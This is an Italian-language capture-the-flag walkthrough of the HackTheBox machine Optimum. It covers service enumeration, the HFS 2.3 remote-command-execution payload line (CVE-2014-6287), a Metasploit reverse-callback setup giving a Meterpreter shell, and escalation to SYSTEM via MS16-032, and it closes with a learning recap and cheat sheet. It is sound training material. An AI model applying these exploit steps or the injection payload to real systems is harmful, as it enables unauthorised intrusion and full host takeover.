@@ -1,0 +1,904 @@
+# HTB — Optimum
+
+## 1. Informazioni iniziali
+
+**Macchina:** Optimum  
+**IP:** `10.129.70.59`  
+**Sistema operativo:** Windows Server 2012 R2 x64
+
+### Obiettivo
+
+- Ottenere accesso iniziale alla macchina
+    
+- Recuperare `user.txt`
+    
+- Effettuare privilege escalation
+    
+- Ottenere accesso come `NT AUTHORITY\SYSTEM`
+    
+- Recuperare la flag dell'Administrator
+    
+
+---
+
+# 2. Enumeration
+
+## Nmap
+
+Il primo passo è stato effettuare una scansione dei servizi e delle versioni:
+
+```bash
+nmap -sC -sV 10.129.70.59
+```
+
+### Risultato
+
+```text
+PORT   STATE SERVICE VERSION
+80/tcp open  http    HttpFileServer httpd 2.3
+|_http-title: HFS /
+|_http-server-header: HFS 2.3
+Service Info: OS: Windows
+```
+
+### Interpretazione
+
+Abbiamo trovato un solo servizio esposto:
+
+```text
+80/tcp → HTTP → HttpFileServer 2.3
+```
+
+La cosa più importante non è solamente sapere che la porta 80 è aperta, ma conoscere **il software e la sua versione**.
+
+Il ragionamento è:
+
+```text
+Porta
+  ↓
+Servizio
+  ↓
+Software
+  ↓
+Versione
+  ↓
+Ricerca vulnerabilità
+```
+
+In questo caso:
+
+```text
+80/tcp
+  ↓
+HTTP
+  ↓
+HttpFileServer
+  ↓
+Versione 2.3
+```
+
+---
+
+# 3. Ricerca della vulnerabilità
+
+Abbiamo utilizzato Searchsploit:
+
+```bash
+searchsploit HttpFileServer 2.3
+```
+
+È comparso:
+
+```text
+Rejetto HttpFileServer 2.3.x - Remote Command Execution
+```
+
+La vulnerabilità è associata a:
+
+**CVE-2014-6287**
+
+Si tratta di una vulnerabilità di **Remote Code Execution (RCE)**.
+
+## RCE
+
+RCE significa che un attaccante può ottenere l'esecuzione di comandi/programmi sul sistema remoto.
+
+È importante però non confondere:
+
+```text
+RCE
+```
+
+con:
+
+```text
+SYSTEM
+```
+
+Sono due cose diverse.
+
+Il possibile percorso è:
+
+```text
+RCE
+ ↓
+esecuzione di codice
+ ↓
+accesso iniziale
+ ↓
+utente compromesso
+ ↓
+eventuale privilege escalation
+ ↓
+SYSTEM
+```
+
+---
+
+# 4. Analisi dell'exploit
+
+Abbiamo analizzato lo script trovato con Searchsploit.
+
+Una parte importante dello script era:
+
+```python
+url = f'http://{sys.argv[1]}:{sys.argv[2]}/?search=%00{{.+exec|{urllib.parse.quote(sys.argv[3])}.}}'
+```
+
+Lo script accettava:
+
+```text
+RHOST
+RPORT
+COMMAND
+```
+
+Il parametro `COMMAND` rappresentava il comando da far eseguire al sistema remoto.
+
+Abbiamo inoltre identificato:
+
+```text
+%00
+```
+
+come rappresentazione URL-encoded del byte NULL:
+
+```text
+%00 → 0x00
+```
+
+LLa vulnerabilità di HFS sfrutta proprio questo comportamento del parser.
+
+---
+
+# 5. Utilizzo di Metasploit
+
+Abbiamo cercato la CVE all'interno di Metasploit:
+
+```
+search cve:2014-6287
+```
+
+Abbiamo trovato:
+
+```
+exploit/windows/http/rejetto_hfs_exec
+```
+
+Abbiamo quindi utilizzato il modulo:
+
+```
+use exploit/windows/http/rejetto_hfs_exec
+```
+
+---
+
+# 6. Configurazione dell'exploit
+
+I parametri principali erano:
+
+```
+RHOSTS = 10.129.70.59
+RPORT  = 80
+LHOST  = 10.10.15.217
+LPORT  = 4444
+```
+
+## RHOSTS
+
+È l'indirizzo del **target**:
+
+```
+RHOSTS → 10.129.70.59
+```
+
+## RPORT
+
+È la porta del servizio vulnerabile sul target:
+
+```
+RPORT → 80
+```
+
+## LHOST
+
+È l'indirizzo della nostra macchina sul quale il target deve effettuare il callback.
+
+Abbiamo utilizzato l'interfaccia VPN HTB:
+
+```
+tun0 → 10.10.15.217
+```
+
+Non abbiamo utilizzato l'indirizzo NAT:
+
+```
+10.0.2.15
+```
+
+perché quello apparteneva alla nostra interfaccia `eth0`, mentre per il collegamento con la rete HTB ci interessava `tun0`.
+
+## LPORT
+
+È la porta sulla quale la nostra macchina ascolta il callback:
+
+```
+LPORT → 4444
+```
+
+---
+
+# 7. Initial Access
+
+Abbiamo eseguito l'exploit e ottenuto una sessione Meterpreter:
+
+```
+meterpreter x86/windows
+```
+
+Abbiamo verificato l'utente con:
+
+```
+getuid
+```
+
+Risultato:
+
+```
+Server username: OPTIMUM\kostas
+```
+
+Quindi avevamo ottenuto accesso alla macchina come:
+
+```
+OPTIMUM\kostas
+```
+
+Non eravamo ancora Administrator.
+
+---
+
+# 8. Verifica dei privilegi
+
+Abbiamo controllato i gruppi dell'utente:
+
+```
+whoami /groups
+```
+
+Tra i gruppi compariva:
+
+```
+BUILTIN\Users
+```
+
+ma non:
+
+```
+BUILTIN\Administrators
+```
+
+Era inoltre presente:
+
+```
+Mandatory Label\Medium Mandatory Level
+```
+
+Quindi l'accesso iniziale era un accesso con privilegi limitati.
+
+---
+
+# 9. User Flag
+
+Dalla sessione Meterpreter siamo entrati nella shell Windows:
+
+```
+shell
+```
+
+Ci trovavamo nella directory:
+
+```
+C:\Users\kostas\Desktop
+```
+
+Abbiamo utilizzato:
+
+```
+dir
+```
+
+e abbiamo trovato:
+
+```
+hfs.exe
+user.txt
+```
+
+La presenza di `user.txt` ci ha permesso di recuperare la user flag.
+
+---
+
+# 10. Verifica degli account
+
+A questo punto abbiamo voluto capire quali account locali fossero presenti:
+
+```
+net user
+```
+
+Risultato:
+
+```
+Administrator
+Guest
+kostas
+```
+
+Poi abbiamo controllato chi apparteneva al gruppo Administrators:
+
+```
+net localgroup administrators
+```
+
+Risultato:
+
+```
+Members
+
+Administrator
+```
+
+Quindi:
+
+```
+kostas → Users
+Administrator → Administrators
+```
+
+`kostas` non aveva privilegi amministrativi.
+
+---
+
+# 11. Serve davvero la Privilege Escalation?
+
+Questa è stata una parte importante del ragionamento.
+
+Non bisogna considerare la privilege escalation come un passaggio automatico dopo ogni initial access.
+
+La domanda corretta è:
+
+> I privilegi che ho ottenuto sono sufficienti per raggiungere il mio obiettivo?
+
+Nel nostro caso l'obiettivo era accedere al Desktop dell'Administrator.
+
+Avevamo:
+
+```
+kostas
+ ↓
+Users
+```
+
+mentre l'obiettivo richiedeva accesso a:
+
+```
+Administrator
+ ↓
+Administrators
+```
+
+Quindi la privilege escalation era necessaria.
+
+---
+
+# 12. Enumerazione della Privilege Escalation
+
+Abbiamo cercato exploit locali Windows all'interno di Metasploit:
+
+```
+search platform:windows type:exploit local privilege
+```
+
+Abbiamo poi ristretto la ricerca considerando Windows Server 2012.
+
+Sono comparsi diversi candidati.
+
+A questo punto abbiamo iniziato a verificare la compatibilità dei moduli invece di eseguirli indiscriminatamente.
+
+Il principio utilizzato è stato:
+
+```
+Sistema operativo
+      ↓
+Versione / Build
+      ↓
+Architettura
+      ↓
+Componente vulnerabile
+      ↓
+Compatibilità del modulo
+      ↓
+Check
+      ↓
+Exploit
+```
+
+---
+
+# 13. Candidato escluso — NVIDIA nvsvc
+
+Uno dei moduli trovati era:
+
+```
+exploit/windows/local/nvidia_nvsvc
+```
+
+Il modulo richiedeva:
+
+```
+Arch: x64
+```
+
+La nostra sessione invece era:
+
+```
+meterpreter x86/windows
+```
+
+Abbiamo quindi eseguito:
+
+```
+check
+```
+
+e ottenuto:
+
+```
+incompatible session architecture: x86
+```
+
+oltre a:
+
+```
+Could not retrieve the start type of the nvsvc service!
+```
+
+e infine:
+
+```
+The target is not exploitable.
+```
+
+### Lezione
+
+Il fatto che un exploit sia associato a Windows non significa automaticamente che sia utilizzabile.
+
+Bisogna verificare la compatibilità.
+
+In questo caso:
+
+```
+Modulo NVIDIA → x64
+Sessione → x86
+```
+
+quindi il candidato è stato scartato.
+
+---
+
+# 14. MS16-032
+
+Tra i moduli disponibili abbiamo trovato:
+
+```
+exploit/windows/local/ms16_032_secondary_logon_handle_privesc
+```
+
+Il modulo era specificamente un exploit di **local privilege escalation**.
+
+Il nome stesso fornisce alcune informazioni:
+
+```
+windows/local/
+```
+
+→ exploit locale Windows
+
+```
+ms16_032
+```
+
+→ riferimento al bollettino di sicurezza Microsoft
+
+```
+secondary_logon
+```
+
+→ componente coinvolto
+
+```
+privesc
+```
+
+→ privilege escalation
+
+---
+
+# 15. Verifica della compatibilità
+
+Abbiamo configurato:
+
+```
+SESSION = 1
+```
+
+La sessione 1 era quella ottenuta precedentemente da HFS.
+
+Il modulo mostrava:
+
+```
+Exploit target:
+
+0  Windows x86
+```
+
+La nostra sessione era:
+
+```
+meterpreter x86/windows
+```
+
+Quindi, a differenza del modulo NVIDIA, questa volta l'architettura della sessione risultava compatibile con il target del modulo.
+
+Anche il nostro `LHOST` era già corretto:
+
+```
+LHOST = 10.10.15.217
+```
+
+---
+
+# 16. Esecuzione della Privilege Escalation
+
+Dopo aver configurato la sessione:
+
+```
+set SESSION 1
+```
+
+abbiamo eseguito:
+
+```
+run
+```
+
+L'exploit ha creato una nuova sessione Meterpreter.
+
+La comparsa di una nuova sessione non è stata considerata sufficiente per dichiarare automaticamente il successo.
+
+Abbiamo verificato l'identità con:
+
+```
+getuid
+```
+
+Risultato:
+
+```
+NT AUTHORITY\SYSTEM
+```
+
+Questo ha confermato definitivamente la privilege escalation.
+
+---
+
+# 17. Risultato finale
+
+Il percorso completo della macchina è stato:
+
+```
+                         OPTIMUM
+                            │
+                            ▼
+                       Nmap scan
+                            │
+                            ▼
+                       TCP/80 HTTP
+                            │
+                            ▼
+                     HFS 2.3
+                            │
+                            ▼
+                     CVE-2014-6287
+                            │
+                            ▼
+                           RCE
+                            │
+                            ▼
+                   Meterpreter session
+                            │
+                            ▼
+                    OPTIMUM\kostas
+                            │
+                            ▼
+                   Privilegi limitati
+                            │
+                            ▼
+                Privilege Escalation
+                            │
+                            ▼
+                       MS16-032
+                            │
+                            ▼
+                 NT AUTHORITY\SYSTEM
+                            │
+                            ▼
+               Administrator's Desktop
+                            │
+                            ▼
+                     Root flag
+```
+
+---
+
+# 18. Attack Pattern da ricordare
+
+La cosa più importante da portare via da Optimum **non è la lista delle CVE**.
+
+È il metodo.
+
+## Pattern generale
+
+```
+ENUMERATION
+     ↓
+SERVICE
+     ↓
+VERSION
+     ↓
+VULNERABILITY
+     ↓
+INITIAL ACCESS
+     ↓
+WHO AM I?
+     ↓
+WHAT PRIVILEGES DO I HAVE?
+     ↓
+IS PRIVILEGE ESCALATION NECESSARY?
+     ↓
+LOCAL ENUMERATION
+     ↓
+CANDIDATE EXPLOIT
+     ↓
+COMPATIBILITY CHECK
+     ↓
+EXPLOIT
+     ↓
+VERIFY PRIVILEGES
+     ↓
+OBJECTIVE
+```
+
+---
+
+# 19. Cosa ho imparato da Optimum
+
+### Enumeration
+
+Devo imparare a passare da:
+
+```
+porta
+```
+
+a:
+
+```
+servizio
+```
+
+poi:
+
+```
+versione
+```
+
+e infine:
+
+```
+possibile vulnerabilità
+```
+
+---
+
+### Initial Access
+
+Devo distinguere:
+
+```
+RCE
+```
+
+da:
+
+```
+Shell
+```
+
+e da:
+
+```
+SYSTEM
+```
+
+Sono livelli differenti.
+
+---
+
+### Privilege Enumeration
+
+Dopo aver ottenuto una shell devo chiedermi:
+
+```
+Chi sono?
+```
+
+e:
+
+```
+Che privilegi ho?
+```
+
+Comandi importanti:
+
+```
+getuid
+whoami /groups
+```
+
+---
+
+### Privilege Escalation
+
+Non devo pensare:
+
+> "Ho ottenuto una shell, quindi ora devo provare tutti gli exploit locali."
+
+Devo prima chiedermi:
+
+> "I miei privilegi attuali sono sufficienti per raggiungere l'obiettivo?"
+
+Se la risposta è no, allora cerco un vettore di privilege escalation.
+
+---
+
+### Exploit Selection
+
+Quando trovo molti exploit, non devo provarli casualmente.
+
+Devo confrontare:
+
+```
+Target OS
+Target version
+Build
+Architecture
+Session architecture
+Vulnerable component
+Exploit target
+```
+
+Il principio è:
+
+```
+EVIDENZA
+   ↓
+IPOTESI
+   ↓
+VERIFICA
+   ↓
+EXPLOIT
+```
+
+---
+
+# 20. Comandi da ricordare
+
+## Enumeration
+
+```
+nmap -sC -sV <IP>
+searchsploit <software> <version>
+```
+
+## Metasploit
+
+```
+search
+use
+show options
+set
+run
+check
+sessions
+sessions -i <ID>
+background
+```
+
+## Meterpreter
+
+```
+getuid
+shell
+background
+```
+
+## Windows CMD
+
+```
+dir
+cd
+type
+whoami
+whoami /groups
+systeminfo
+net user
+net localgroup administrators
+```
+
+---
+
+# 21. La lezione principale di Optimum
+
+Optimum mi ha insegnato un processo riutilizzabile:
+
+> **Prima raccolgo informazioni, poi formulo un'ipotesi, verifico che l'ipotesi sia compatibile con il sistema e solo dopo provo l'exploit.**
+
+Il punto non è ricordare:
+
+```
+Optimum = CVE-2014-6287 + MS16-032
+```
+
+Il punto è imparare a riconoscere:
+
+```
+Service
+  ↓
+Version
+  ↓
+Vulnerability
+  ↓
+Initial Access
+  ↓
+User
+  ↓
+Privileges
+  ↓
+Privilege Escalation
+  ↓
+SYSTEM
+```
+
+Questo è il pattern che dovrò cercare di riconoscere anche sulle prossime macchine.
